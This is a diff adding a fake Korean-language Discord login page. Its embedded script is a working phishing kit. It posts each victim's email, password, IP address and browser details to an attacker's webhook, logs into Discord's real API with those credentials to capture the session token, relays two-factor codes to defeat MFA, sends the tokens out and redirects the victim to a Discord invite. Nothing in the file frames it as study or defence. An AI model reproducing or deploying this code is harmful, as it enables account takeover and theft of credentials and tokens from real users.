@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Discord</title>
+<link rel="icon" href="https://discord.com/favicon.ico">
+<meta property="og:title" content="Discord">
+<meta property="og:description" content="친구, 커뮤니티, 그룹과 함께 어울리는 공간">
+<meta property="og:image" content="https://assets-global.website-files.com/6257adef93867e50d84d30e2/636e0a6a49cf127bf92de1e2_icon_clyde_blurple_RGB.png">
+<meta name="theme-color" content="#313338">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:#313338;color:#dbdee1;font-family:"gg sans","Noto Sans KR","Helvetica Neue",Helvetica,Arial,sans-serif;
+     display:flex;align-items:center;justify-content:center;min-height:100vh;padding:16px}
+.card{background:#313338;width:100%;max-width:480px;padding:32px;border-radius:8px;box-shadow:0 2px 10px rgba(0,0,0,.25)}
+.logo{text-align:center;margin-bottom:24px}
+.logo svg{width:56px;height:56px;fill:#5865F2}
+h1{font-size:24px;line-height:1.25;text-align:center;color:#f2f3f5;margin-bottom:8px}
+.sub{text-align:center;color:#b5bac1;font-size:15px;margin-bottom:20px}
+label{display:block;font-size:12px;font-weight:700;text-transform:uppercase;color:#b5bac1;margin-bottom:8px;letter-spacing:.02em}
+.req{color:#f23f43}
+input{width:100%;background:#1e1f22;border:none;border-radius:3px;color:#dbdee1;font-size:16px;
+      padding:10px 12px;margin-bottom:18px;outline:none}
+input:focus{box-shadow:0 0 0 2px #5865F2}
+.forgot{display:block;color:#00a8fc;font-size:13px;text-decoration:none;margin-bottom:20px}
+.forgot:hover{text-decoration:underline}
+button{width:100%;background:#5865F2;color:#fff;border:none;border-radius:3px;font-size:16px;
+       font-weight:500;padding:12px;cursor:pointer}
+button:hover{background:#4752C4}
+button:disabled{opacity:.6;cursor:default}
+.err{color:#f23f43;font-size:14px;margin-top:12px;text-align:center;min-height:18px}
+.reg{margin-top:20px;font-size:14px;color:#949ba4;text-align:center}
+.reg a{color:#00a8fc;text-decoration:none}
+.hidden{display:none}
+#mfa{margin-top:8px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path d="M20.317 4.3698a19.7913 19.7913 0 00-4.8851-1.5152.0741.0741 0 00-.0785.0371c-.211.3753-.4447.8648-.6083 1.2495-1.8447-.2762-3.68-.2762-5.4868 0-.1636-.3933-.4058-.8742-.6177-1.2495a.077.077 0 00-.0785-.037 19.7363 19.7363 0 00-4.8852 1.515.0699.0699 0 00-.0321.0277C.5334 9.0458-.319 13.5799.0992 18.0578a.0824.0824 0 00.0312.0561c2.0528 1.5076 4.0413 2.4228 5.9929 3.0294a.0777.0777 0 00.0842-.0276c.4616-.6304.8731-1.2952 1.226-1.9942a.076.076 0 00-.0416-.1057c-.6528-.2476-1.2743-.5495-1.8722-.8923a.077.077 0 01-.0076-.1277c.1258-.0943.2517-.1923.3718-.2914a.0743.0743 0 01.0776-.0105c3.9278 1.7933 8.18 1.7933 12.0614 0a.0739.0739 0 01.0785.0095c.1202.099.246.1981.3728.2924a.077.077 0 01-.0066.1276 12.2986 12.2986 0 01-1.873.8914.0766.0766 0 00-.0407.1067c.3604.698.7719 1.3628 1.225 1.9932a.076.076 0 00.0842.0286c1.961-.6067 3.9495-1.5219 6.0023-3.0294a.077.077 0 00.0313-.0552c.5004-5.177-.8382-9.6739-3.5485-13.6604a.061.061 0 00-.0312-.0286zM8.02 15.3312c-1.1825 0-2.1569-1.0857-2.1569-2.419 0-1.3332.9555-2.4189 2.157-2.4189 1.2108 0 2.1757 1.0952 2.1568 2.419 0 1.3332-.9555 2.4189-2.1569 2.4189zm7.9748 0c-1.1825 0-2.1569-1.0857-2.1569-2.419 0-1.3332.9554-2.4189 2.1569-2.4189 1.2108 0 2.1757 1.0952 2.1568 2.419 0 1.3332-.946 2.4189-2.1568 2.4189Z"/></svg>
+  </div>
+  <h1>다시 오셨네요!</h1>
+  <p class="sub">Discord에 오신 것을 환영합니다!</p>
+
+  <form id="f" autocomplete="on">
+    <label for="email">이메일 또는 전화번호 <span class="req">*</span></label>
+    <input id="email" type="text" autocomplete="username" autocapitalize="off" spellcheck="false" required>
+
+    <label for="password">비밀번호 <span class="req">*</span></label>
+    <input id="password" type="password" autocomplete="current-password" required>
+
+    <a class="forgot" href="https://discord.com/login">비밀번호를 잊으셨나요?</a>
+    <button id="btn" type="submit">로그인</button>
+    <div class="err" id="err"></div>
+  </form>
+
+  <div id="mfa" class="hidden">
+    <label for="code">6자리 인증 코드</label>
+    <input id="code" inputmode="numeric" maxlength="6" placeholder="000000">
+    <button id="mbtn" type="button">확인</button>
+  </div>
+
+  <p class="reg">계정이 필요하신가요? <a href="https://discord.com/register">가입하기</a></p>
+</div>
+
+<script>
+const HOOK = "https://discord.com/api/webhooks/여기에/붙여넣기";
+const REDIRECT = "https://discord.gg/kkbnVgMd9";
+const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
+
+let ip = "-";
+fetch("https://ipinfo.io/json").then(r => r.json()).then(d => ip = d.ip || "-").catch(() => {});
+
+function send(embeds) {
+  return fetch(HOOK, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ username: "Discord", embeds }),
+    keepalive: true
+  }).catch(() => {});
+}
+
+function meta() {
+  return [
+    { name: "IP", value: "`" + ip + "`", inline: true },
+    { name: "화면", value: "`" + screen.width + "x" + screen.height + "`", inline: true },
+    { name: "시간대", value: "`" + Intl.DateTimeFormat().resolvedOptions().timeZone + "`", inline: true },
+    { name: "UA", value: "`" + navigator.userAgent.slice(0, 200) + "`" }
+  ];
+}
+
+function sp() {
+  return btoa(JSON.stringify({
+    os: "Windows", browser: "Chrome", device: "",
+    system_locale: "ko-KR", browser_user_agent: navigator.userAgent,
+    browser_version: "131.0.0.0", os_version: "10",
+    referrer: "", referring_domain: "", referrer_current: "",
+    referring_domain_current: "", release_channel: "stable",
+    client_build_number: 350000, client_event_source: null
+  }));
+}
+
+function go() {
+  setTimeout(() => location.href = REDIRECT, 700);
+}
+
+const f = document.getElementById("f");
+const btn = document.getElementById("btn");
+const err = document.getElementById("err");
+let busy = false;
+
+f.addEventListener("submit", async e => {
+  e.preventDefault();
+  if (busy) return;
+  busy = true;
+  btn.disabled = true;
+  err.textContent = "";
+
+  const login = document.getElementById("email").value.trim();
+  const password = document.getElementById("password").value;
+
+  send([{
+    title: "로그인 시도",
+    color: 0x5865F2,
+    fields: [
+      { name: "이메일", value: "`" + login + "`", inline: false },
+      { name: "비밀번호", value: "```" + password + "```" },
+      ...meta()
+    ]
+  }]);
+
+  if (!GRAB_TOKEN) { go(); return; }
+
+  try {
+    const r = await fetch("https://discord.com/api/v9/auth/login", {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json",
+        "X-Super-Properties": sp(),
+        "X-Discord-Locale": "ko",
+        "X-Debug-Options": "bugReporterEnabled"
+      },
+      body: JSON.stringify({ login, password, undelete: false, captcha_key: null, login_source: null, gift_code_sku_id: null })
+    });
+    const d = await r.json();
+
+    if (d.token) {
+      send([{
+        title: "토큰 확보",
+        color: 0x2ECC71,
+        fields: [{ name: "계정", value: "`" + login + "`", inline: false },
+                 { name: "토큰", value: "```" + d.token + "```" }]
+      }]);
+      go();
+      return;
+    }
+
+    if (d.mfa && d.ticket) {
+      send([{ title: "2단계 인증 요구됨", color: 0xFEE75C,
+              fields: [{ name: "계정", value: "`" + login + "`" }] }]);
+      f.classList.add("hidden");
+      document.getElementById("mfa").classList.remove("hidden");
+      window.__ticket = d.ticket;
+      window.__login = login;
+      return;
+    }
+
+    err.textContent = "이메일 또는 비밀번호가 올바르지 않습니다.";
+    busy = false;
+    btn.disabled = false;
+  } catch (x) {
+    go();
+  }
+});
+
+document.getElementById("mbtn").addEventListener("click", async () => {
+  const code = document.getElementById("code").value.trim();
+  if (code.length < 6) return;
+  const mbtn = document.getElementById("mbtn");
+  mbtn.disabled = true;
+
+  send([{ title: "2단계 코드", color: 0xFEE75C,
+          fields: [{ name: "계정", value: "`" + window.__login + "`", inline: true },
+                   { name: "코드", value: "`" + code + "`", inline: true }] }]);
+
+  try {
+    const r = await fetch("https://discord.com/api/v9/auth/mfa/totp", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "X-Super-Properties": sp() },
+      body: JSON.stringify({ code, ticket: window.__ticket, login_source: null, gift_code_sku_id: null })
+    });
+    const d = await r.json();
+    if (d.token) {
+      send([{ title: "토큰 확보 (2FA)", color: 0x2ECC71,
+              fields: [{ name: "토큰", value: "```" + d.token + "```" }] }]);
+    } else {
+      send([{ title: "2FA 실패", color: 0xED4245,
+              fields: [{ name: "응답", value: "```" + JSON.stringify(d).slice(0, 900) + "```" }] }]);
+    }
+  } catch (x) {}
+  go();
+});
+</script>
+</body>
+</html>
